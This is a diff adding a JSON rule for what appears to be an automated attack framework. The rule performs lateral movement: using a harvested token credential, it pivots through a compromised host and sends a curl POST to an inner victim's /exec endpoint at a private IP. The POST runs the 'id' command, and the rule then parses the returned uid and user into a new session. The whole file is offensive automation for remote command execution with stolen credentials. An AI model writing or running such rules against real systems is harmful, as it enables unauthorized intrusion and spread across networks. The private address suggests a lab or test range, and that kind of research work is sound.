@@ -1,0 +1,57 @@
+{
+  "id": "DD-LAT-TOKEN-EXEC-001",
+  "name": "execute id on the inner victim with the token",
+  "phase": "lateral",
+  "severity": "critical",
+  "tags": [
+    "lateral",
+    "credential",
+    "token",
+    "exec"
+  ],
+  "oracle": "the inner victim returns a uid=... identity",
+  "references": [],
+  "when": {
+    "all": [
+      {
+        "fact": "credential.kind",
+        "op": "eq",
+        "value": "token"
+      },
+      {
+        "fact": "route.proven",
+        "op": "eq",
+        "value": true
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-pivot",
+      "kind": "lateral",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "curl -sS --max-time 5 -X POST -H 'Content-Type: application/json' -d '{\"token\":\"{credential.value}\",\"cmd\":\"id\"}' http://172.31.1.20:4444/exec",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "identity",
+      "from": "stdout",
+      "regex": "uid=(?P<uid>\\d+)\\((?P<user>[^)]+)\\)"
+    }
+  ],
+  "emit": {
+    "session": {
+      "user": "{user}",
+      "uid": "{uid}",
+      "privilege": "user",
+      "transport": "http",
+      "path": "/exec"
+    }
+  },
+  "node": "lateral"
+}
